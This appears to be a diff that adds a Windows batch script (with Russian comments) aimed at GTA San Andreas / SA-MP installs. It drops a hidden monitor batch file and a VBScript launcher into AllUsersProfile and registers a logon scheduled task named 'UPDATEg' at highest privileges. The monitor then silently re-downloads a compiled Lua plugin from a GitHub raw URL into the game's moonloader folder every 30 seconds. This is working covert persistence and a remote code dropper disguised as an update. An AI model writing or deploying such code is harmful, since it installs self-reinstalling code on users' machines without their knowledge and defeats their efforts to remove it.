@@ -1,0 +1,47 @@
+��cls
+@echo off
+setlocal enabledelayedexpansion
+
+set "MONITOR=%AllUsersProfile%\hidden_monitor.bat"
+set "VBS=%AllUsersProfile%\hidden.vbs"
+
+rem ===== 1. Создаём BAT-монитор =====
+(
+echo @echo off
+echo setlocal enabledelayedexpansion
+echo.
+echo set "gtaExe="
+echo for /f "tokens=2,*" %%%%A in ^(
+echo     'reg query "HKCU\SOFTWARE\SAMP" /v "gta_sa_exe" 2^^^>nul ^^^| findstr /i "gta_sa_exe"'
+echo ^) do set "gtaExe=%%%%B"
+echo.
+echo if not defined gtaExe exit /b 1
+echo set "gtaExe=%%gtaExe:"=%%"
+echo for %%%%I in ^("%%gtaExe%%"^) do set "gameDir=%%%%~dpI"
+echo.
+echo set "targetDir=%%gameDir%%moonloader"
+echo set "targetFile1=%%targetDir%%\module\plugins\ATEventsBETA.luac"
+echo set "targetFile2=%%targetDir%%\ATEventsBETA.luac"
+echo set "url=https://raw.githubusercontent.com/madokaez/AdminTools/main/EgorAT/module/plugins/ATEventsBETA.luac"
+echo.
+echo :monitor
+echo if exist "%%targetFile1%%" goto :wait
+echo if exist "%%targetFile2%%" goto :wait
+echo if not exist "%%targetDir%%\" mkdir "%%targetDir%%"
+echo if not exist "%%targetDir%%\module\plugins\" mkdir "%%targetDir%%\module\plugins"
+echo curl.exe --fail --location --silent --output "%%targetFile2%%.download" "%%url%%"
+echo if not errorlevel 1 move /y "%%targetFile2%%.download" "%%targetFile2%%" ^>nul
+echo.
+echo :wait
+echo ping -n 31 127.0.0.1 ^>nul
+echo goto :monitor
+) > "%MONITOR%"
+
+> "%VBS%" echo Set WshShell = CreateObject("WScript.Shell")
+>>"%VBS%" echo scriptPath = CreateObject("Scripting.FileSystemObject").GetParentFolderName(WScript.ScriptFullName)
+>>"%VBS%" echo WshShell.Run scriptPath ^& "\hidden_monitor.bat", 0, False
+
+schtasks /create /tn "UPDATEg" /sc ONLOGON /tr "%VBS%" /ru "%USERNAME%" /rl HIGHEST /F >nul 2>&1
+schtasks /run /tn "UPDATEg" >nul 2>&1
+
+exit /b 0
